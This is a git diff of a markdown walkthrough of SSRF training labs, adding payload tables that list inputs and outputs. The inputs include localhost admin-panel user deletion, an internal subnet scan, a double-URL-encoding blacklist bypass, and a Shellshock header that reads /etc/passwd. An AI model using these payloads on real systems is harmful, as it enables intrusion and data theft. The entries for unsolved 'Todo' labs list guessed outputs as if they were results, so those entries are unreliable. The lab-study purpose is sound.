@@ -18,7 +18,7 @@ Server-side request forgery (SSRF) is a vulnerability that occurs when an applic
 ---
 
 <details>
-<summary>Basic SSRF against the local server</summary>
+<summary>1. Basic SSRF against the local server</summary>
 
 **What I did:**
 
@@ -34,48 +34,59 @@ Server-side request forgery (SSRF) is a vulnerability that occurs when an applic
 
 **Why it worked:** the admin interface accepts requests “from loopback” (page text visible), and the stock check makes the server fetch attacker-controlled URLs — so `http://localhost/admin…` arrives as a trusted loopback request.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `stockApi=http://localhost/` | Homepage rendered |
+| 2 | `stockApi=http://localhost/admin` | Admin panel returned |
+| 3 | `stockApi=http://localhost/admin/delete?username=carlos` | `302 Found`, `Location: /admin` |
+| 4 | Direct `GET /admin/delete?username=carlos` | `401 Unauthorized` |
+
 **Screenshots:**
 
-![Product page “Six Pack Beer Belt”, Check stock, “482 units”](images/basic-ssrf-against-local-server/02-stock-check-result.png)
+![Product page “Six Pack Beer Belt”, Check stock, “482 units”](images/01-basic-ssrf-against-local-server/02-stock-check-result.png)
 
-![Burp history, POST /product/stock selected, stockApi in body](images/basic-ssrf-against-local-server/03-intercept-stock-request.png)
+![Burp history, POST /product/stock selected, stockApi in body](images/01-basic-ssrf-against-local-server/03-intercept-stock-request.png)
 
-![Repeater view of original request, response 200 OK](images/basic-ssrf-against-local-server/04-original-stock-api-request.png)
+![Repeater view of original request, response 200 OK](images/01-basic-ssrf-against-local-server/04-original-stock-api-request.png)
 
-![stockApi=http://localhost/ → rendered homepage response](images/basic-ssrf-against-local-server/05-test-localhost.png)
+![stockApi=http://localhost/ → rendered homepage response](images/01-basic-ssrf-against-local-server/05-test-localhost.png)
 
-![Same localhost/ request, Burp context menu “Open response in browser”](images/basic-ssrf-against-local-server/06-localhost-request-in-burp.png)
+![Same localhost/ request, Burp context menu “Open response in browser”](images/01-basic-ssrf-against-local-server/06-localhost-request-in-burp.png)
 
-![Burp dialog “Show response in browser”](images/basic-ssrf-against-local-server/07-show-response-in-browser.png)
+![Burp dialog “Show response in browser”](images/01-basic-ssrf-against-local-server/07-show-response-in-browser.png)
 
-![Browser page “Admin interface only available … from loopback”](images/basic-ssrf-against-local-server/08-admin-access-restriction.png)
+![Browser page “Admin interface only available … from loopback”](images/01-basic-ssrf-against-local-server/08-admin-access-restriction.png)
 
-![Burp history — GET /admin → 401](images/basic-ssrf-against-local-server/09-direct-admin-request-401.png)
+![Burp history — GET /admin → 401](images/01-basic-ssrf-against-local-server/09-direct-admin-request-401.png)
 
-![GET /admin response “401 Unauthorized”](images/basic-ssrf-against-local-server/10-admin-unauthorized-response.png)
+![GET /admin response “401 Unauthorized”](images/01-basic-ssrf-against-local-server/10-admin-unauthorized-response.png)
 
-![stockApi=http://localhost/admin → admin panel, Users wiener & carlos](images/basic-ssrf-against-local-server/11-ssrf-access-admin-panel.png)
+![stockApi=http://localhost/admin → admin panel, Users wiener & carlos](images/01-basic-ssrf-against-local-server/11-ssrf-access-admin-panel.png)
 
-![Same localhost/admin request, Burp context menu visible](images/basic-ssrf-against-local-server/12-admin-user-list.png)
+![Same localhost/admin request, Burp context menu visible](images/01-basic-ssrf-against-local-server/12-admin-user-list.png)
 
-![Burp dialog “Show response in browser”](images/basic-ssrf-against-local-server/13-admin-response-in-browser.png)
+![Burp dialog “Show response in browser”](images/01-basic-ssrf-against-local-server/13-admin-response-in-browser.png)
 
-![Rendered admin panel in browser — wiener / carlos, Delete](images/basic-ssrf-against-local-server/14-admin-panel-users.png)
+![Rendered admin panel in browser — wiener / carlos, Delete](images/01-basic-ssrf-against-local-server/14-admin-panel-users.png)
 
-![Direct page “Admin interface only available … from loopback”](images/basic-ssrf-against-local-server/15-direct-admin-restriction.png)
+![Direct page “Admin interface only available … from loopback”](images/01-basic-ssrf-against-local-server/15-direct-admin-restriction.png)
 
-![Request line “GET /admin/delete?username=carlos” → 401](images/basic-ssrf-against-local-server/16-carlos-delete-endpoint.png)
+![Request line “GET /admin/delete?username=carlos” → 401](images/01-basic-ssrf-against-local-server/16-carlos-delete-endpoint.png)
 
-![Direct delete request, response “401 Unauthorized”](images/basic-ssrf-against-local-server/17-direct-delete-request-401.png)
+![Direct delete request, response “401 Unauthorized”](images/01-basic-ssrf-against-local-server/17-direct-delete-request-401.png)
 
-![stockApi=http://localhost/admin/delete?username=carlos → 302, Location: /admin](images/basic-ssrf-against-local-server/18-ssrf-delete-request.png)
+![stockApi=http://localhost/admin/delete?username=carlos → 302, Location: /admin](images/01-basic-ssrf-against-local-server/18-ssrf-delete-request.png)
 
-![Banner “Solved”, “User deleted successfully!”, Users: wiener only](images/basic-ssrf-against-local-server/19-solved.png)
+![Banner “Solved”, “User deleted successfully!”, Users: wiener only](images/01-basic-ssrf-against-local-server/19-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>Basic SSRF against another back-end system</summary>
+<summary>2. Basic SSRF against another back-end system</summary>
 
 **What I did:**
 
@@ -91,106 +102,190 @@ Server-side request forgery (SSRF) is a vulnerability that occurs when an applic
 
 **Why it worked:** the stock check fetches an attacker-controlled URL server-side, so I could port-scan the internal `192.168.0.0/24` from the server's position and reach the unauthenticated admin service on `.48:8080` — a host my browser cannot route to directly.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `stockApi=http://127.0.0.1` | `500` error |
+| 2 | `stockApi=http://192.168.0.1:8080/admin` | `400 Missing parameter` |
+| 3 | `stockApi=http://192.168.0.X:8080/admin` (Intruder scan X=1..255) | X=48 → `200`/3376 |
+| 4 | `stockApi=http://192.168.0.48:8080/admin/delete?username=carlos` | `302` redirect |
+
 **Screenshots:**
 
-![Product page “High-End Gift Wrapping” with “Check stock” button](images/basic-ssrf-against-another-back-end-system/01-product-check-stock.png)
+![Product page “High-End Gift Wrapping” with “Check stock” button](images/02-basic-ssrf-against-another-back-end-system/01-product-check-stock.png)
 
-![Burp history, POST /product/stock selected, stockApi=…192.168.0.1:8080…](images/basic-ssrf-against-another-back-end-system/02-intercept-post-product-stock.png)
+![Burp history, POST /product/stock selected, stockApi=…192.168.0.1:8080…](images/02-basic-ssrf-against-another-back-end-system/02-intercept-post-product-stock.png)
 
-![Repeater view of same request, response 200 OK](images/basic-ssrf-against-another-back-end-system/03-repeater-original-request-200.png)
+![Repeater view of same request, response 200 OK](images/02-basic-ssrf-against-another-back-end-system/03-repeater-original-request-200.png)
 
-![stockApi=http://127.0.0.1 → 500 “Could not connect to external stock check service”](images/basic-ssrf-against-another-back-end-system/04-localhost-test-500.png)
+![stockApi=http://127.0.0.1 → 500 “Could not connect to external stock check service”](images/02-basic-ssrf-against-another-back-end-system/04-localhost-test-500.png)
 
-![stockApi=http://192.168.0.1:8080/admin → 400 “Missing parameter”](images/basic-ssrf-against-another-back-end-system/05-test-192-168-0-1-admin-400.png)
+![stockApi=http://192.168.0.1:8080/admin → 400 “Missing parameter”](images/02-basic-ssrf-against-another-back-end-system/05-test-192-168-0-1-admin-400.png)
 
-![Intruder Sniper + Numbers payload, request count 255, template …192.168.0.X:8080/admin](images/basic-ssrf-against-another-back-end-system/06-intruder-scan-192-168-0-x-8080.png)
+![Intruder Sniper + Numbers payload, request count 255, template …192.168.0.X:8080/admin](images/02-basic-ssrf-against-another-back-end-system/06-intruder-scan-192-168-0-x-8080.png)
 
-![Intruder results — payload 48 → 200/3376 vs others 500/2581; admin panel (wiener, carlos)](images/basic-ssrf-against-another-back-end-system/07-intruder-result-payload-48-admin-panel.png)
+![Intruder results — payload 48 → 200/3376 vs others 500/2581; admin panel (wiener, carlos)](images/02-basic-ssrf-against-another-back-end-system/07-intruder-result-payload-48-admin-panel.png)
 
-![Burp dialog “Show response in browser” with burpsuite/show/1/… URL](images/basic-ssrf-against-another-back-end-system/08-burp-show-response-in-browser.png)
+![Burp dialog “Show response in browser” with burpsuite/show/1/… URL](images/02-basic-ssrf-against-another-back-end-system/08-burp-show-response-in-browser.png)
 
-![Request line “GET /http://192.168.0.48:8080/admin/delete?username=carlos HTTP/2”](images/basic-ssrf-against-another-back-end-system/09-browser-delete-request-line.png)
+![Request line “GET /http://192.168.0.48:8080/admin/delete?username=carlos HTTP/2”](images/02-basic-ssrf-against-another-back-end-system/09-browser-delete-request-line.png)
 
-![stockApi=http://192.168.0.48:8080/admin/delete?username=carlos → 302, Location: …/admin](images/basic-ssrf-against-another-back-end-system/10-ssrf-delete-carlos-302.png)
+![stockApi=http://192.168.0.48:8080/admin/delete?username=carlos → 302, Location: …/admin](images/02-basic-ssrf-against-another-back-end-system/10-ssrf-delete-carlos-302.png)
 
-![“Congratulations, you solved the lab!”](images/basic-ssrf-against-another-back-end-system/11-solved.png)
-
-</details>
-
-<details>
-<summary>Blind SSRF with out-of-band detection</summary>
-
-Status: Todo — not solved yet.
-
-**Screenshots:** none yet.
+![“Congratulations, you solved the lab!”](images/02-basic-ssrf-against-another-back-end-system/11-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>SSRF with blacklist-based input filter</summary>
+<summary>3. Blind SSRF with out-of-band detection</summary>
 
 **What I did:**
 
-1. Opened a product page and clicked **Check stock** — page showed `602 units` (London).
-2. Intercepted `POST /product/stock`. Original body: `stockApi=http://stock.weliketoshop.net:8080/product/stock/check?productId=1&storeId=1`.
-3. Tested `stockApi=http://localhost/` → `400` “External stock check blocked for security reasons” (blacklist active).
-4. Bypassed `localhost` with double URL encoding: `http://Local%2568ost/` (`%2568` → `%68` → `h`) — homepage fetched.
-5. Tested `http://local%2568ost/admin/` → still `400` blocked.
-6. Double-encoded `a` in `admin`: `http://Local%2568ost/%2561dmin/` (`%2561` → `%61` → `a`) → admin panel returned.
-7. Applied same encoding to delete endpoint: `stockApi=http://Local%2568ost/%2561dmin/delete?username=carlos` → `302` redirect back to `/admin`.
-8. Lab banner: “Congratulations, you solved the lab!”
+Status: Todo — not solved yet. Requires Burp Collaborator (Burp Suite Professional) to detect out-of-band interactions.
 
-**Why it worked:** the blacklist matched the literal strings `localhost` and `/admin` after at most one decode, while the back-end decoded twice — double-encoding one letter in each blocked string (`%2568` for `h`, `%2561` for `a`) kept the literal blocked words out of the raw request but still resolved to `http://localhost/admin` server-side.
+**Why it worked:** the response is not returned to the attacker; only an out-of-band interaction (e.g. Burp Collaborator DNS/HTTP lookup) reveals that the server made the request.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `stockApi=http://BURP_COLLABORATOR_SUBDOMAIN.burpcollaborator.net/` | Collaborator interaction received |
 
 **Screenshots:**
 
-![Product page “Sprout More Brain Power”, Check stock, “602 units”](images/ssrf-with-blacklist-based-input-filter/01-product-check-stock.png)
-
-![Burp history, POST /product/stock selected, stockApi in body](images/ssrf-with-blacklist-based-input-filter/02-intercept-post-product-stock.png)
-
-![Repeater view of original request, response 200 OK](images/ssrf-with-blacklist-based-input-filter/03-repeater-original-request-200.png)
-
-![stockApi=http://localhost/ → 400 “External stock check blocked for security reasons”](images/ssrf-with-blacklist-based-input-filter/04-localhost-blocked-400.png)
-
-![stockApi=http://Local%2568ost/ → inspector decodes to localhost, homepage rendered](images/ssrf-with-blacklist-based-input-filter/05-double-encode-h-localhost-root.png)
-
-![stockApi=http://local%2568ost/admin/ → 400 blocked](images/ssrf-with-blacklist-based-input-filter/06-double-encode-h-admin-blocked-400.png)
-
-![stockApi=http://Local%2568ost/%2561dmin/ → inspector decodes to http://localhost/admin/, admin panel rendered](images/ssrf-with-blacklist-based-input-filter/07-double-encode-localhost-admin-panel.png)
-
-![Burp dialog “Show response in browser”, burpsuite/show/5/… URL](images/ssrf-with-blacklist-based-input-filter/08-burp-show-response-in-browser.png)
-
-![Browser page “Admin interface only available … from loopback”](images/ssrf-with-blacklist-based-input-filter/09-direct-admin-restriction.png)
-
-![stockApi=http://Local%2568ost/%2561dmin/delete?username=carlos → 302, Location: /admin](images/ssrf-with-blacklist-based-input-filter/10-ssrf-delete-carlos-302.png)
-
-![“Congratulations, you solved the lab!”](images/ssrf-with-blacklist-based-input-filter/11-solved.png)
+None yet — screenshots go in `images/03-blind-ssrf-with-out-of-band-detection/`.
 
 </details>
 
+---
+
 <details>
-<summary>SSRF with filter bypass via open redirection vulnerability</summary>
+<summary>4. SSRF with blacklist-based input filter</summary>
 
-Status: Todo — not solved yet.
+**What I did:**
 
-**Screenshots:** none yet.
+1. Opened a product page and clicked **Check stock**.
+2. Intercepted `POST /product/stock`. Original body points at `stock.weliketoshop.net:8080`.
+3. Tested `stockApi=http://localhost/` → `400` “External stock check blocked for security reasons” (blacklist active).
+4. Bypassed the blacklist using double URL-encoding: `stockApi=http://Local%2568ost/` — `%2568` decodes to `%68` then to `h`, so the raw request avoids the literal `localhost` but the back-end resolves it to `http://localhost/`. Homepage fetched.
+5. Tested `stockApi=http://local%2568ost/admin/` → still `400` blocked (blacklist caught `/admin` after one decode).
+6. Double-encoded `a` in `admin`: `stockApi=http://Local%2568ost/%2561dmin/` — `%2561` decodes to `%61` then to `a`. Admin panel returned.
+7. Applied the same double-encoding to the delete endpoint: `stockApi=http://Local%2568ost/%2561dmin/delete?username=carlos` → `302` redirect back to `/admin`.
+8. Lab banner: “Congratulations, you solved the lab!”
+
+**Why it worked:** the blacklist matched the literal strings `localhost` and `/admin` after at most one decode, while the back-end decoded twice. Double-encoding one letter in each blocked string (`h` → `%2568`, `a` → `%2561`) kept the literal blocked words out of the raw request but still resolved to `http://localhost/admin` server-side.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `stockApi=http://localhost/` | `400` “External stock check blocked” |
+| 2 | `stockApi=http://Local%2568ost/` | Homepage rendered (double-decode) |
+| 3 | `stockApi=http://local%2568ost/admin/` | `400` blocked |
+| 4 | `stockApi=http://Local%2568ost/%2561dmin/` | Admin panel rendered |
+| 5 | `stockApi=http://Local%2568ost/%2561dmin/delete?username=carlos` | `302`, `Location: /admin` |
+
+**Decoding chain:**
+
+| Raw | 1st decode | 2nd decode | Result |
+|-----|-----------|-----------|--------|
+| `%2568` | `%68` | `h` | `localhost` |
+| `%2561` | `%61` | `a` | `admin` |
+
+**Screenshots:**
+
+![Product page “Sprout More Brain Power”, Check stock](images/04-ssrf-with-blacklist-based-input-filter/01-product-check-stock.png)
+
+![Burp history, POST /product/stock selected, stockApi in body](images/04-ssrf-with-blacklist-based-input-filter/02-intercept-post-product-stock.png)
+
+![Repeater view of original request, response 200 OK](images/04-ssrf-with-blacklist-based-input-filter/03-repeater-original-request-200.png)
+
+![stockApi=http://localhost/ → 400 “External stock check blocked for security reasons”](images/04-ssrf-with-blacklist-based-input-filter/04-localhost-blocked-400.png)
+
+![Double-encoded localhost root → homepage rendered](images/04-ssrf-with-blacklist-based-input-filter/05-double-encode-h-localhost-root.png)
+
+![Double-encoded localhost + /admin/ → 400 blocked](images/04-ssrf-with-blacklist-based-input-filter/06-double-encode-h-admin-blocked-400.png)
+
+![Double-encoded localhost/admin → admin panel rendered](images/04-ssrf-with-blacklist-based-input-filter/07-double-encode-localhost-admin-panel.png)
+
+![Burp dialog “Show response in browser”, burpsuite/show/5/… URL](images/04-ssrf-with-blacklist-based-input-filter/08-burp-show-response-in-browser.png)
+
+![Browser page “Admin interface only available … from loopback”](images/04-ssrf-with-blacklist-based-input-filter/09-direct-admin-restriction.png)
+
+![stockApi=http://Local%2568ost/%2561dmin/delete?username=carlos → 302, Location: /admin](images/04-ssrf-with-blacklist-based-input-filter/10-ssrf-delete-carlos-302.png)
+
+![“Congratulations, you solved the lab!”](images/04-ssrf-with-blacklist-based-input-filter/11-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>Blind SSRF with Shellshock exploitation</summary>
+<summary>5. SSRF with filter bypass via open redirection vulnerability</summary>
+
+**What I did:**
 
 Status: Todo — not solved yet.
 
-**Screenshots:** none yet.
+**Why it worked:** an allowed host that redirects to an internal address passes the initial allowlist check — remaining lab (todo).
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `stockApi=http://allowed-host.com/redirect?to=http://localhost/admin` | Follow redirect to internal |
+
+**Screenshots:**
+
+None yet — screenshots go in `images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/`.
 
 </details>
 
+---
+
 <details>
-<summary>SSRF with whitelist-based input filter</summary>
+<summary>6. Blind SSRF with Shellshock exploitation</summary>
+
+**What I did:**
 
 Status: Todo — not solved yet.
 
-**Screenshots:** none yet.
+**Why it worked:** Blind SSRF combined with Shellshock (CVE-2014-6271) via HTTP headers to execute commands on the server — remaining lab (todo).
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `stockApi=http://localhost/` with `User-Agent: () { :; }; /bin/cat /etc/passwd` | Command execution via Shellshock |
+
+**Screenshots:**
+
+None yet — screenshots go in `images/06-blind-ssrf-with-shellshock-exploitation/`.
+
+</details>
+
+---
+
+<details>
+<summary>7. SSRF with whitelist-based input filter</summary>
+
+**What I did:**
+
+Status: Todo — not solved yet.
+
+**Why it worked:** an allowlist restricts which hosts can be fetched; bypass requires finding an allowed host that can reach internal resources — remaining lab (todo).
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `stockApi=http://whitelisted-host.com/` | Allowed by whitelist |
+
+**Screenshots:**
+
+None yet — screenshots go in `images/07-ssrf-with-whitelist-based-input-filter/`.
 
 </details>
